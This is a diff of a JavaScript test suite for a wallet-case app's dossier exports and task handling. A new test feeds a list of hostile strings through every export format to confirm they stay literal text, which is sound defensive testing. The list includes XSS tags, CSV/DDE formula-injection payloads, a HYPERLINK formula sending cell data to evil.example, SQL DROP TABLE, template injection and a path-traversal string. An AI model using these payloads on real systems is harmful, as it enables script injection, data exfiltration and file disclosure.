@@ -20,6 +20,8 @@ const jsonbText = value => value === null || typeof value !== 'object' ? JSON.st
     .sort((a, b) => Buffer.byteLength(a) - Buffer.byteLength(b) || Buffer.compare(Buffer.from(a), Buffer.from(b)))
     .map(key => `${JSON.stringify(key)}: ${jsonbText(value[key])}`).join(', ')}}`;
 /** The hash of a journal row, as core_audit_hash and assets/verify-case.html compute it. */
+/** A task row as the functions give it: without the owner, and without the reason the fixture keeps for read_case_tasks. */
+const taskOf = row => Object.fromEntries(Object.entries(row).filter(([key]) => key !== 'owner_id' && key !== 'reason'));
 const auditHash = (row, owner) => sha256([row.prev_hash, String(row.seq), owner, row.at, row.actor_kind, row.actor_id ?? '', row.action,
   row.object_kind, row.object_id, row.detail_sha256].join('\n'));
 
@@ -35,6 +37,21 @@ function mockDatabase({ lifecycleRpc, graphVersionMatches = [], graphNameMatches
   const reports = [];
   const searches = [];
   const journal = [];
+  // Rows of core_tasks (20261217030000_core_signals_tasks.sql) with the reason of their last close or reopen, and the signals
+  // each task holds by its id.
+  const tasks = [];
+  const taskSignals = new Map();
+  // task_open_case: the first version of a new case from the owner's task; the task goes into work and keeps the case.
+  function openTaskCase({ p_owner, p_task, p_rev, p_case, p_document }) {
+    const row = tasks.find(item => item.id === p_task && item.owner_id === p_owner);
+    if (!row) return 'not_found';
+    if (row.case_id === p_case) return 'saved';
+    if (p_rev !== row.rev) return 'conflict';
+    if (row.state === 'done' || row.kind === 'notice' || row.case_id || cases.some(item => item.id === p_case)) return 'invalid_transition';
+    assert.equal(commitCase(p_owner, p_case, 0, p_document), 1);
+    Object.assign(row, { case_id: p_case, state: 'in_work', rev: row.rev + 1 });
+    return 'saved';
+  }
   let raced = false;
   let storageFull = false;
   // One row of the owner's chain, as core_audit writes it (20261217020000_core_audit.sql).
@@ -227,7 +244,8 @@ function mockDatabase({ lifecycleRpc, graphVersionMatches = [], graphNameMatches
   }
   return {
     fillStorage: () => { storageFull = true; },
-    packages, jobs, jobStates, cases, versions, mentions, transactionAnalyses, personalLabels, reports, searches, journal, race: () => { raced = true; },
+    packages, jobs, jobStates, cases, versions, mentions, transactionAnalyses, personalLabels, reports, searches, journal, tasks, taskSignals,
+    race: () => { raced = true; },
     storageClient: () => ({
       from(table) {
         const rows = { wallet_case_packages: packages, wallet_deep_check_jobs: jobs, wallet_cases: cases, wallet_case_versions: versions, wallet_address_mentions: mentions, wallet_transaction_analyses: transactionAnalyses,
@@ -313,6 +331,17 @@ function mockDatabase({ lifecycleRpc, graphVersionMatches = [], graphNameMatches
         if (name === 'log_case_export') return { data: logCaseExport(args) };
         if (name === 'read_core_audit') return { data: readCoreAudit(args) };
         if (name === 'verify_core_audit') return { data: verifyCoreAudit(args) };
+        // read_case_tasks: the tasks of the owner's case, oldest first, at most 100, in the fields the dossier prints.
+        if (name === 'read_case_tasks') return { data: tasks.filter(row => row.owner_id === p_owner && row.case_id === p_case)
+          .sort((a, b) => a.created_at.localeCompare(b.created_at) || a.id.localeCompare(b.id)).slice(0, 100)
+          .map(row => structuredClone(Object.fromEntries(['id', 'kind', 'source', 'origin_ref', 'title', 'state', 'priority', 'disposition',
+            'signal_count', 'created_at', 'updated_at', 'reason'].map(key => [key, row[key]])))) };
+        // read_core_task: the owner's task with its signals; another owner's task is null.
+        if (name === 'read_core_task') {
+          const row = tasks.find(item => item.id === args.p_task && item.owner_id === p_owner);
+          return { data: row ? structuredClone({ task: taskOf(row), signals: taskSignals.get(row.id) ?? [], history: [] }) : null };
+        }
+        if (name === 'task_open_case') return { data: openTaskCase(args) };
         if (name === 'search_wallet_workspace') {
           searches.push(args);
           return { data: [] };
@@ -345,7 +374,7 @@ function mockDatabase({ lifecycleRpc, graphVersionMatches = [], graphNameMatches
   };
 }
 
-function loadApp(db, { fetchSolidReceipt, waitForTron, bitcoinOutage, tronHistory, bitcoinHistory, historyCalls = [], renderer, onDossierDocument, monitorAlerts, monitoredWallets, ofacByChain = {}, checkReports = {}, budget = {} } = {}) {
+function loadApp(db, { fetchSolidReceipt, waitForTron, bitcoinOutage, tronHistory, bitcoinHistory, historyCalls = [], renderer, onDossierDocument, monitoredWallets, ofacByChain = {}, checkReports = {}, budget = {} } = {}) {
   const root = path.join(__dirname, '..', 'src');
   const modules = new Map();
   const afterTasks = [];
@@ -465,7 +494,6 @@ function loadApp(db, { fetchSolidReceipt, waitForTron, bitcoinOutage, tronHistor
     entities: resolve(path.join(root, 'app/api/entities/route')),
     entityLinks: resolve(path.join(root, 'lib/entities/model')),
     monitoring: monitoredWallets ? resolve(path.join(root, 'app/api/monitoring/route')) : undefined,
-    alerts: monitorAlerts ? resolve(path.join(root, 'app/api/monitor-alerts/route')) : undefined,
     transferReview: resolve(path.join(root, 'app/api/cases/[id]/transfer-review/route')),
     receipts: resolve(path.join(root, 'app/api/cases/[id]/receipts/route')),
     dossier: renderer ? resolve(path.join(root, 'app/api/cases/[id]/dossier/route')) : undefined,
@@ -492,6 +520,7 @@ function loadApp(db, { fetchSolidReceipt, waitForTron, bitcoinOutage, tronHistor
     caseServer: resolve(path.join(root, 'lib/cases/server')),
     checkRoute: () => resolve(path.join(root, 'app/api/check/route')),
     loadGraphHistory: resolve(path.join(root, 'lib/cases/load-graph-history')).loadGraphHistory,
+    load: file => resolve(path.join(root, file)),
   };
 }
 
@@ -1640,6 +1669,92 @@ test('an old version still opens; its schema 4 ZIP verifies offline with the dec
   await refused({ bytes: crafted.bytes, hash: genuine }, /checksum/);
 });
 
+// Strings someone could put into a public list's entry name, the title of an own task or a reason (core test 11, C-15, C-16).
+const HOSTILE = [
+  '<script>alert("x")</script>',
+  '<img src=x onerror=alert(1)>',
+  '=HYPERLINK("https://evil.example/?q="&A1;"Нажмите")',
+  '+cmd|\' /C calc\'!A0',
+  '-2+3+cmd|\' /C calc\'!A0',
+  '@SUM(1+1)*cmd|\' /C calc\'!A0',
+  '"; DROP TABLE core_tasks; --',
+  "{{constructor.constructor('alert(1)')()}} ${7*7}",
+  '[ссылка](javascript:alert(1)) &amp; &lt;b&gt;',
+  '../../../etc/passwd',
+];
+/** A reason of 20 characters or more: the string itself, padded at its end. */
+const reasonOf = text => text.padEnd(20, '.');
+/** A row of core_tasks as the fixture keeps it, with the reason of its last close or reopen. */
+const taskFixture = patch => ({ id: crypto.randomUUID(), owner_id: 'alice', kind: 'todo', source: null, origin_ref: null, title: 'Задача', state: 'open',
+  priority: 'normal', due_at: null, case_id: null, disposition: null, prior_task_id: null, repeat: false, signal_count: 0, max_severity: null,
+  capped_count: 0, rev: 0, created_at: stamp, updated_at: stamp, reason: null, ...patch });
+/** The envelope of a radar signal about the fixture's TRON address (contract §6, version 1). */
+const radarEnvelope = (reportId, facts) => ({ v: 1, source: 'monitor', sourceRef: { kind: 'report', id: reportId, sha256: 'e'.repeat(64) },
+  kind: 'wallet.listed', rule: { code: 'monitor.list', version: 1 }, severity: 'high', dataKind: 'public', subjects: ['wallet:tron:' + tron],
+  occurredAt: null, detectedAt: stamp, coverage: { state: 'complete', notes: [] }, dedupeKey: `monitor:tron:${tron}:${'f'.repeat(64)}`,
+  groupKey: 'wallet:tron:' + tron, facts });
+/** Every text of an XLSX workbook, entities decoded; and whether any of its sheets holds a formula. */
+function workbookTexts(bytes) {
+  const { unzipSync: unzipExcel } = require(require.resolve('fflate', { paths: [require.resolve('write-excel-file/node')] }));
+  const files = Object.entries(unzipExcel(bytes)).map(([name, file]) => [name, Buffer.from(file).toString()]);
+  const decode = text => text.replace(/&(lt|gt|quot|apos|amp|#x?[0-9a-f]+);/gi, (_, entity) => ({ lt: '<', gt: '>', quot: '"', apos: "'", amp: '&' })[entity]
+    ?? String.fromCodePoint(entity[1].toLowerCase() === 'x' ? parseInt(entity.slice(2), 16) : Number(entity.slice(1))));
+  const texts = files.flatMap(([, xml]) => [...xml.matchAll(/<t(?:\s[^>]*)?>([\s\S]*?)<\/t>/g)].map(match => decode(match[1])));
+  return { texts, formulas: files.some(([name, xml]) => name.startsWith('xl/worksheets/') && /<f[\s>]/.test(xml)) };
+}
+/** A CSV cell as a spreadsheet must see it: a leading formula sign is neutralised with an apostrophe. */
+const csvNeutral = text => /^[\s﻿]*[=+\-@]|^[\t\r\n]/.test(text) ? `'${text}` : text;
+const htmlText = text => text.replaceAll('&', '&amp;').replaceAll('<', '&lt;').replaceAll('>', '&gt;').replaceAll('"', '&quot;').replaceAll("'", '&#x27;');
+
+test('core 15 (C2): the signals a version cites verify offline by their own sums; a changed body or a dossier listing other signals is refused', async () => {
+  const { createHash } = require('node:crypto');
+  const { unzipSync, zipSync } = require('fflate');
+  const sha = bytes => createHash('sha256').update(bytes).digest('hex');
+  const owner = '0f8fad5b-d9cb-469f-a165-70867728950e';
+  const db = mockDatabase();
+  const app = loadApp(db, { renderer: await import('@react-pdf/renderer') });
+  const envelope = radarEnvelope('0f8b1a52-3c1e-4d47-9a52-6f0e0c1d2e3f', { level: 'high', score: 90,
+    reasons: [{ kind: 'list', code: 'OFAC_SDN_MATCH', name: 'Public entry' }, { kind: 'score', reference: 40, score: 90 }] });
+  const body = JSON.stringify(envelope);
+  const signal = { id: '7d1e5f0a-2b3c-4d5e-8f90-a1b2c3d4e5f6', receivedAt: stamp, sha256: sha256(body), body };
+  const later = { ...signal, id: '7d1e5f0a-2b3c-4d5e-8f90-a1b2c3d4e5f7', body: body.replace('"score":90', '"score":95') };
+  later.sha256 = sha256(later.body);
+  const document = { title: 'From a task', notes: '', positions: {}, addresses: [{ chain: 'tron', address: tron }], snapshots: [], signals: [signal, later] };
+  await db.storageClient().rpc('commit_wallet_case', { p_owner: owner, p_case: id, p_base: 0, p_document: document });
+  // A version whose stored sum of a signal is not the sum of its body (a damaged text) does not verify, though its own sum matches.
+  await db.storageClient().rpc('commit_wallet_case', { p_owner: owner, p_case: id, p_base: 1, p_document: { ...document,
+    signals: [signal, { ...later, sha256: signal.sha256 }] } });
+  const download = version => app.dossier.POST(new Request(`https://wallet.example/api/cases/${id}/dossier?version=${version}&format=zip&lang=en`,
+    { method: 'POST', headers: { authorization: owner } }), { params: Promise.resolve({ id }) });
+  const check = offlineVerifier();
+  const response = await download(1);
+  assert.equal(response.status, 200);
+  const genuine = response.headers.get('x-manifest-sha256');
+  const zip = Buffer.from(await response.arrayBuffer());
+  const lines = await check(zip, genuine);
+  assert.ok(lines.includes('Signals in the version · 2. Each sum matches its text.'), lines.join('\n'));
+  const damaged = await download(2);
+  await assert.rejects(check(Buffer.from(await damaged.arrayBuffer()), damaged.headers.get('x-manifest-sha256')), /do not match/);
+  // The dossier lists the signals of the version; one changed, dropped or added there is refused even with a consistent manifest.
+  const files = unzipSync(zip);
+  const text = name => Buffer.from(files[name]).toString();
+  const repack = changes => {
+    const next = { ...files, ...Object.fromEntries(Object.entries(changes).map(([name, value]) => [name, Buffer.from(value)])) };
+    const manifest = JSON.parse(text('manifest.json'));
+    manifest.files = manifest.files.map(entry => ({ ...entry, size: next[entry.name].length, sha256: sha(next[entry.name]) }));
+    next['manifest.json'] = Buffer.from(JSON.stringify(manifest) + '\n');
+    return zipSync(next);
+  };
+  const dossier = JSON.parse(text('dossier.json'));
+  const changed = body.replace('Public entry', 'Another entry');
+  for (const signals of [[{ ...dossier.signals[0], body: changed }, dossier.signals[1]], [{ ...dossier.signals[0], body: changed, sha256: sha256(changed) }, dossier.signals[1]],
+    dossier.signals.slice(1), [...dossier.signals, { ...dossier.signals[0], id: crypto.randomUUID() }]]) {
+    await assert.rejects(check(repack({ 'dossier.json': JSON.stringify({ ...dossier, signals }) })), /do not match/);
+  }
+  // Repacked unchanged, the package still verifies with its signals.
+  assert.ok((await check(repack({}))).includes('Signals in the version · 2. Each sum matches its text.'));
+});
+
 test('a case closed as «suspicion» shows the code, its list, «одобрено автором» and the reason in every export (core 7)', async () => {
   const renderer = await import('@react-pdf/renderer');
   const documents = [];
@@ -1735,6 +1850,137 @@ test('traps in the owner\'s personal lists and their labels and notes reach no e
   assert.deepEqual(await packed.json(), { error: 'case_personal_data' });
   for (const format of ['json', 'csv', 'xlsx', 'pdf']) {
     for (const text of await texts(format, 'en')) assert.doesNotMatch(text, /TRAP/, `${format} of the older version`);
+  }
+});
+
+test('core 11 (C2): hostile strings as signal facts, an own task title and a reason stay literal text on the page and in PDF, CSV, XLSX and ZIP', async () => {
+  const renderer = await import('@react-pdf/renderer');
+  const documents = [];
+  const db = mockDatabase();
+  const app = loadApp(db, { renderer, onDossierDocument: value => documents.push(value) });
+  const { unzipSync } = require('fflate');
+  const { createElement } = require('react');
+  const { renderToStaticMarkup } = require('react-dom/server');
+  const reportId = '0f8b1a52-3c1e-4d47-9a52-6f0e0c1d2e3f';
+  const envelope = radarEnvelope(reportId, { level: 'high', score: 90, reasons: HOSTILE.map(name => ({ kind: 'list', code: 'OFAC_SDN_MATCH', name })) });
+  const body = JSON.stringify(envelope);
+  const signal = { id: '7d1e5f0a-2b3c-4d5e-8f90-a1b2c3d4e5f6', receivedAt: stamp, sha256: sha256(body), body };
+  await db.storageClient().rpc('commit_wallet_case', { p_owner: 'alice', p_case: id, p_base: 0, p_document: { title: 'Hostile', notes: '', positions: {},
+    addresses: [{ chain: 'tron', address: tron }], snapshots: [], signals: [signal] } });
+  HOSTILE.forEach((title, index) => db.tasks.push(taskFixture({ case_id: id, title, state: 'done', disposition: 'explained', reason: reasonOf(title),
+    created_at: new Date(Date.parse(stamp) + index * 1000).toISOString() })));
+  const get = (format, lang) => app.dossier[format === 'zip' ? 'POST' : 'GET'](new Request(
+    `https://wallet.example/api/cases/${id}/dossier?version=1&lang=${lang}&format=${format}`,
+    { method: format === 'zip' ? 'POST' : 'GET', headers: { authorization: 'alice' } }), { params: Promise.resolve({ id }) });
+  for (const lang of ['ru', 'en']) {
+    const ru = lang === 'ru';
+    const facts = HOSTILE.map(name => `${ru ? 'Новое совпадение со списком' : 'New list match'} · OFAC_SDN_MATCH · ${name}`);
+    const reasons = HOSTILE.map(reasonOf);
+    // The page: the facts of the signal, the title in the list and the reason in the task journal are text, never markup.
+    const screen = app.load('programs/relay/inbox/TaskScreen');
+    const shown = app.load('core/signals/model').readSignal({ id: signal.id, received_at: stamp, body, sha256: signal.sha256 });
+    const html = renderToStaticMarkup(createElement('main', null,
+      createElement('ol', null, createElement(screen.SignalFacts, { signal: shown, lang })),
+      createElement('ul', null, db.tasks.map(row => createElement(app.load('core/tasks/TaskList').TaskRow, { key: row.id, task: taskOf(row), lang }))),
+      createElement(screen.TaskJournalRows, { lang, rows: db.tasks.flatMap((task, index) => [
+        { seq: 3 * index + 1, at: stamp, actor_kind: 'owner', action: 'task.open', detail: JSON.stringify({ kind: 'todo', title: task.title, priority: 'normal' }) },
+        { seq: 3 * index + 2, at: stamp, actor_kind: 'owner', action: 'task.comment', detail: JSON.stringify({ text: task.title }) },
+        { seq: 3 * index + 3, at: stamp, actor_kind: 'owner', action: 'task.close', detail: JSON.stringify({ rev: 1, from: 'open', to: 'done',
+          disposition: 'explained', reason: task.reason }) }]) })));
+    for (const [index, title] of HOSTILE.entries()) {
+      for (const text of [facts[index], title, `${ru ? 'Название' : 'Title'}: ${title}`, `${ru ? 'Причина' : 'Reason'}: ${reasons[index]}`]) {
+        assert.ok(html.includes(htmlText(text)), `page ${lang}: ${text}`);
+      }
+    }
+    assert.doesNotMatch(html, /<script|<img|href="javascript:|onerror=alert\(1\)>/i, `page ${lang}`);
+    // JSON keeps the exact strings.
+    const json = await (await get('json', lang)).json();
+    assert.deepEqual(json.tasks.map(task => [task.title, task.reason]), HOSTILE.map((title, index) => [title, reasons[index]]));
+    assert.deepEqual(json.signals.map(item => [item.body, item.sha256]), [[body, signal.sha256]]);
+    // CSV: each string in a cell of its own, exactly as written; a leading formula sign gets an apostrophe.
+    const checkCsv = text => {
+      const rows = app.csvCells(text);
+      assert.deepEqual(rows.filter(row => row[2] === 'task').map(row => row[12]), HOSTILE.map(csvNeutral), `CSV titles ${lang}`);
+      assert.deepEqual(rows.filter(row => row[2] === 'task_reason').map(row => row[13]), reasons.map(csvNeutral), `CSV reasons ${lang}`);
+      assert.deepEqual(rows.filter(row => row[2] === 'signal_fact').map(row => row[13]).slice(1), facts, `CSV facts ${lang}`);
+      for (const row of rows.filter(row => ['task', 'task_reason', 'signal', 'signal_fact'].includes(row[2]))) {
+        for (const cell of row) assert.doesNotMatch(cell, /^[\s﻿]*[=+\-@]/, `CSV ${lang}: a formula sign leads «${cell}»`);
+      }
+    };
+    checkCsv(await (await get('csv', lang)).text());
+    // XLSX: text cells with the exact strings; no formula anywhere.
+    const workbook = workbookTexts(new Uint8Array(await (await get('xlsx', lang)).arrayBuffer()));
+    assert.equal(workbook.formulas, false, `XLSX ${lang}`);
+    for (const text of [...HOSTILE, ...reasons]) assert.ok(workbook.texts.includes(text), `XLSX ${lang}: ${text}`);
+    const factsCell = workbook.texts.find(text => text.startsWith(ru ? 'Уровень после проверки' : 'Level after the check'));
+    for (const fact of facts) assert.ok(factsCell.split('\n').includes(fact), `XLSX facts ${lang}: ${fact}`);
+    // PDF: the same strings as text.
+    assert.equal((await get('pdf', lang)).status, 200);
+    const pdf = pdfText(documents.at(-1));
+    for (const text of [...HOSTILE, ...reasons, ...facts]) assert.ok(pdf.includes(text), `PDF ${lang}: ${text}`);
+    // ZIP: the dossier keeps them exactly, the version text keeps the signal's exact body, the CSV and the PDF inside as above.
+    const files = unzipSync(new Uint8Array(await (await get('zip', lang)).arrayBuffer()));
+    assert.deepEqual(JSON.parse(Buffer.from(files['dossier.json'])).tasks.map(task => task.title), HOSTILE);
+    assert.equal(JSON.parse(Buffer.from(files['version.json'])).signals[0].body, body);
+    checkCsv(Buffer.from(files['dossier.csv']).toString());
+    for (const text of [...HOSTILE, ...reasons, ...facts]) assert.ok(pdfText(documents.at(-1)).includes(text), `PDF in ZIP ${lang}: ${text}`);
+  }
+});
+
+test('core 16 (C2): a case opened from a radar task whose report and personal lists hold traps exports none of them in any format', async () => {
+  const renderer = await import('@react-pdf/renderer');
+  const documents = [];
+  const db = mockDatabase();
+  const app = loadApp(db, { renderer, onDossierDocument: value => documents.push(value) });
+  const { unzipSync } = require('fflate');
+  // The radar saves its report with the owner's personal matches; the owner's lists hold traps for the address and its peer.
+  const reportId = '0f8b1a52-3c1e-4d47-9a52-6f0e0c1d2e3f';
+  const trap = { address: tron, category: 'blacklist', label: 'TRAP-LABEL', reason: 'TRAP-NOTE', source: 'https://trap.example/TRAP-SOURCE',
+    scope: 'address', listId: 'TRAP-LIST', updated_at: stamp };
+  const report = { id: reportId, chain: 'tron', address: tron, score: 92, level: 'high', verdict: 'high', complete: true, methodologyVersion: 'tron-v2',
+    coverage: 'monitoring_ofac_onchain', generatedAt: stamp, sources: [], facts: {},
+    flags: [{ code: 'OFAC_SDN_MATCH', source: 'ofac_sdn', severity: 'high', params: { name: 'Public entry' } }],
+    counterparties: [{ address: party, inUsdt: 0, outUsdt: 50, flags: [] }],
+    evidence: [{ txId: 'd'.repeat(64), from: [tron], to: [party], amount: 50, asset: 'USDT', attribution: 'direct' }],
+    personalMatches: [trap, { ...trap, address: party, scope: 'counterparty' }] };
+  db.reports.push({ id: reportId, owner_id: 'alice', chain: 'tron', address: tron, created_at: stamp, report });
+  for (const [chain, address] of [['tron', tron], ['tron', party]]) db.personalLabels.push({ id: checkId, owner_id: 'alice', chain, address, active: true,
+    category: 'TRAP-CATEGORY', label: 'TRAP-LABEL', reason: 'TRAP-NOTE', source: 'https://trap.example/TRAP-SOURCE', list_name: 'TRAP-LIST', updated_at: stamp });
+  // The radar's own signal for the rise: the personal match is dropped (C-33), the public list entry stays.
+  const draft = app.load('programs/graph/radar/signal').radarSignal(report, [{ kind: 'personal_list', scope: 'address' }, { kind: 'list', code: 'OFAC_SDN_MATCH' }], 'a'.repeat(64));
+  const body = JSON.stringify({ ...draft, sourceRef: { kind: 'report', id: reportId, sha256: 'e'.repeat(64) } });
+  assert.doesNotMatch(body, /TRAP/);
+  const task = taskFixture({ kind: 'triage', source: 'monitor', origin_ref: 'wallet:tron:' + tron, title: 'wallet.listed · tron TA4Wt1…PQxm', priority: 'high',
+    signal_count: 1, max_severity: 'high' });
+  db.tasks.push(task);
+  db.taskSignals.set(task.id, [{ id: '7d1e5f0a-2b3c-4d5e-8f90-a1b2c3d4e5f6', received_at: stamp, body, sha256: sha256(body) }]);
+  const tasks = app.load('app/api/tasks/[id]/route');
+  const act = (json, owner = 'alice') => tasks.POST(new Request(`https://wallet.example/api/tasks/${task.id}`, { method: 'POST',
+    headers: { authorization: owner, 'content-type': 'application/json' }, body: JSON.stringify(json) }), { params: Promise.resolve({ id: task.id }) });
+  assert.equal((await act({ action: 'open_case', rev: 0, caseId: id, lang: 'ru' }, 'bob')).status, 404);
+  assert.equal((await act({ action: 'open_case', rev: 5, caseId: id, lang: 'ru' })).status, 409);
+  assert.equal(db.versions.length, 0);
+  const opened = await act({ action: 'open_case', rev: 0, caseId: id, lang: 'ru' });
+  assert.equal(opened.status, 200);
+  assert.deepEqual(await opened.json(), { caseId: id });
+  const [version] = db.versions;
+  assert.deepEqual([version.document.addresses, version.document.signals.map(item => item.body), version.document.snapshots.map(item => item.id)],
+    [[{ chain: 'tron', address: tron }], [body], [reportId]]);
+  assert.doesNotMatch(JSON.stringify(version.document), /TRAP/);
+  const get = (format, lang) => app.dossier[format === 'zip' ? 'POST' : 'GET'](new Request(
+    `https://wallet.example/api/cases/${id}/dossier?version=1&lang=${lang}&format=${format}`,
+    { method: format === 'zip' ? 'POST' : 'GET', headers: { authorization: 'alice' } }), { params: Promise.resolve({ id }) });
+  for (const lang of ['ru', 'en']) {
+    for (const format of ['json', 'csv', 'xlsx', 'pdf', 'zip']) {
+      const response = await get(format, lang);
+      assert.equal(response.status, 200, `${format} ${lang}`);
+      const bytes = new Uint8Array(await response.arrayBuffer());
+      const texts = format === 'zip' ? Object.values(unzipSync(bytes)).map(file => Buffer.from(file).toString())
+        : format === 'xlsx' ? workbookTexts(bytes).texts : [Buffer.from(bytes).toString('latin1'), Buffer.from(bytes).toString()];
+      if (format === 'pdf' || format === 'zip') texts.push(pdfText(documents.at(-1)));
+      for (const text of texts) assert.doesNotMatch(text, /TRAP/, `${format} ${lang}`);
+      if (format === 'json') assert.deepEqual(JSON.parse(texts[1]).tasks.map(item => [item.id, item.state]), [[task.id, 'in_work']]);
+    }
   }
 });
 
@@ -1889,177 +2135,33 @@ test('analyst conclusion pins both networks to the cited version, handles retrie
   assert.deepEqual(historyCalls, []);
 });
 
-test('monitor queue records private TRON and BTC status history and opens one case per alert', async () => {
-  const ids = [id, checkId];
-  const reports = [tron, btc].map((address, index) => ({
-    id: ids[index], owner_id: 'alice',
-    report: { address, chain: index ? 'bitcoin' : 'tron', counterparties: [], generatedAt: stamp, flags: [], level: 'low' },
-  }));
-  const events = reports.map((row, index) => ({
-    id: row.id, owner_id: row.owner_id, monitor_id: row.id, report_id: row.id, status: 'new', created_at: stamp, case_id: null,
-    status_revision: 0, close_reason: null,
-    changes: { transactions: [(index ? 'c' : 'd').repeat(64)], rise: [{ kind: 'list', code: 'OFAC_COUNTERPARTY' }] },
-    monitor: { owner_id: row.owner_id, address: row.report.address, chain: row.report.chain },
-  }));
-  const cases = mockDatabase();
-  const history = [];
-  function applyStatus(event, next, reason = null) {
-    if (event.status === next) return;
-    history.unshift({ alert_id: event.id, owner_id: event.owner_id, revision: ++event.status_revision,
-      previous_status: event.status, status: next, reason, changed_at: stamp });
-    event.status = next;
-    event.close_reason = reason;
-  }
-  const db = {
-    storageClient: () => ({
-      from(table) {
-        const tableRows = { wallet_monitor_events: events, wallet_reports: reports, wallet_monitor_alert_history: history }[table];
-        if (!tableRows) return cases.storageClient().from(table);
-        let rows = tableRows.slice();
-        const ordering = [];
-        return {
-          eq(key, value) {
-            rows = rows.filter(row => key === 'monitor.owner_id' ? row.monitor.owner_id === value : row[key] === value);
-            return this;
-          },
-          select() { return this; },
-          not(key, operator, value) {
-            assert.deepEqual([key, operator, value], ['changes->rise', 'is', null]);
-            rows = rows.filter(row => row.changes.rise);
-            return this;
-          },
-          order(key, { ascending }) { ordering.push({ key, ascending }); return this; },
-          or(expression) {
-            const match = /^created_at\.lt\.(.+),and\(created_at\.eq\.(.+),id\.lt\.([\da-f-]+)\)$/.exec(expression);
-            assert.ok(match);
-            assert.equal(match[1], match[2]);
-            rows = rows.filter(row => row.created_at < match[1] || row.created_at === match[1] && row.id < match[3]);
-            return this;
-          },
-          async range(start, end) {
-            for (const {key, ascending} of ordering.reverse()) rows.sort((a,b) => (a[key] > b[key] ? 1 : a[key] < b[key] ? -1 : 0) * (ascending ? 1 : -1));
-            return { data: structuredClone(rows.slice(start, end + 1)) };
-          },
-          async maybeSingle() { return { data: rows[0] ?? null }; },
-        };
-      },
-      async rpc(name, args) {
-        if (name === 'set_wallet_monitor_alert_status') {
-          const event = events.find(row => row.owner_id === args.p_owner && row.id === args.p_alert);
-          if (!event) return { data: 'not_found' };
-          if (event.status === args.p_status && event.close_reason === args.p_reason
-            && [0, 1].includes(event.status_revision - args.p_revision)) return { data: 'ok' };
-          if (event.status_revision !== args.p_revision || event.status === args.p_status) return { data: 'conflict' };
-          applyStatus(event, args.p_status, args.p_reason);
-          return { data: 'ok' };
-        }
-        assert.equal(name, 'open_wallet_monitor_case');
-        const event = events.find(row => row.owner_id === args.p_owner && row.id === args.p_event);
-        if (event.case_id) return { data: event.case_id };
-        event.case_id = crypto.randomUUID();
-        if (event.status === 'new') applyStatus(event, 'in_progress');
-        await cases.storageClient().rpc('commit_wallet_case', {
-          p_owner: args.p_owner, p_case: event.case_id, p_base: 0, p_document: args.p_document,
-        });
-        return { data: event.case_id };
-      },
-    }),
-  };
-  const app = loadApp(db, { monitorAlerts: true });
-  const request = (query, owner = 'alice', body) => new Request(`https://wallet.example/api/monitor-alerts?${query}`, {
-    method: body ? 'POST' : 'GET', headers: owner ? { authorization: owner } : {},
-    body: body ? JSON.stringify(body) : undefined,
-  });
-  assert.equal((await app.alerts.GET(request('status=bad'))).status, 400);
-  assert.equal((await app.alerts.GET(request('status=new', null))).status, 401);
-  assert.deepEqual((await (await app.alerts.GET(request('status=new', 'bob'))).json()).alerts, []);
-  assert.equal((await (await app.alerts.GET(request('status=new'))).json()).alerts.length, 2);
-  const filtered = await (await app.alerts.GET(request(`status=new&monitor=${checkId}`))).json();
-  assert.deepEqual(filtered.alerts.map(alert => alert.monitor.chain), ['bitcoin']);
-  assert.deepEqual((await (await app.alerts.GET(request(`status=new&monitor=${checkId}`, 'bob'))).json()).alerts, []);
-  for (const [index, event] of events.entries()) {
-    const open = { action: 'case', id: event.id, lang: 'ru' };
-    assert.equal((await app.alerts.POST(request('', 'bob', open))).status, 404);
-    const responses = await Promise.all([1, 2].map(() => app.alerts.POST(request('', 'alice', open))));
-    const [first, second] = await Promise.all(responses.map(response => response.json()));
-    assert.ok(first.id);
-    assert.deepEqual(first, second);
-    assert.equal(event.status, 'in_progress');
-    const caseView = await (await app.detail.GET(request(''), { params: Promise.resolve({ id: first.id }) })).json();
-    assert.equal(caseView.document.snapshots[0].id, reports[index].id);
-    assert.equal(caseView.document.addresses[0].chain, reports[index].report.chain);
-    assert.equal(caseView.document.monitorAlert.id, event.id);
-    const close = { action: 'status', id: event.id, status: 'closed', revision: event.status_revision };
-    assert.equal((await app.alerts.POST(request('', 'alice', close))).status, 400);
-    assert.equal((await app.alerts.POST(request('', 'alice', { ...close, reason: ' '.repeat(10) }))).status, 400);
-    assert.equal((await app.alerts.POST(request('', 'alice', { ...close, reason: 'x'.repeat(501) }))).status, 400);
-    const reason = index ? 'Reviewed BTC evidence' : 'Reviewed TRON evidence';
-    const action = { ...close, reason: `  ${reason}  ` };
-    assert.equal((await app.alerts.POST(request('', 'bob', action))).status, 404);
-    assert.equal((await app.alerts.POST(request('', 'alice', action))).status, 200);
-    assert.equal((await app.alerts.POST(request('', 'alice', action))).status, 200);
-    assert.equal((await app.alerts.POST(request('', 'alice', { ...action, reason: 'Stale overwrite' }))).status, 409);
-    assert.equal((await app.alerts.GET(request(`history=${event.id}`, 'bob'))).status, 404);
-    assert.equal((await app.alerts.GET(request(`history=${event.id}`, null))).status, 401);
-    const audit = await (await app.alerts.GET(request(`history=${event.id}`))).json();
-    assert.deepEqual(audit.history.map(item => [item.revision, item.previous_status, item.status, item.reason]),
-      [[2, 'in_progress', 'closed', reason], [1, 'new', 'in_progress', null]]);
-    assert.equal(audit.more, false);
-    const reopened = { action: 'status', id: event.id, status: 'in_progress', revision: 2 };
-    assert.equal((await app.alerts.POST(request('', 'alice', reopened))).status, 200);
-    assert.equal(event.close_reason, null);
-    assert.equal((await app.alerts.POST(request('', 'alice', { ...action, revision: 3 }))).status, 200);
-    assert.deepEqual(await (await app.alerts.POST(request('', 'alice', open))).json(), first);
-    assert.equal(event.status, 'closed');
-  }
-  assert.deepEqual((await (await app.alerts.GET(request('status=new'))).json()).alerts, []);
-  assert.equal((await (await app.alerts.GET(request('status=closed'))).json()).alerts.length, 2);
-  assert.equal((await app.alerts.GET(request('status=all'))).status, 400);
-  for (const original of events.slice()) {
-    const additions = Array.from({ length: 30 }, (_, index) => ({
-      ...original, id: crypto.randomUUID(), status: index % 2 ? 'in_progress' : 'new',
-    }));
-    events.push(...additions);
-    const query = 'status=all&monitor=' + original.monitor_id;
-    const first = await (await app.alerts.GET(request(query))).json();
-    assert.equal(first.more, true);
-    assert.equal(first.alerts.length, 30);
-    assert.ok(first.alerts.every(row => row.monitor.address === original.monitor.address));
-    const second = await (await app.alerts.GET(request(query + '&page=1'))).json();
-    assert.equal(second.more, false);
-    assert.equal(second.alerts.length, 1);
-    const ordered = [...first.alerts, ...second.alerts];
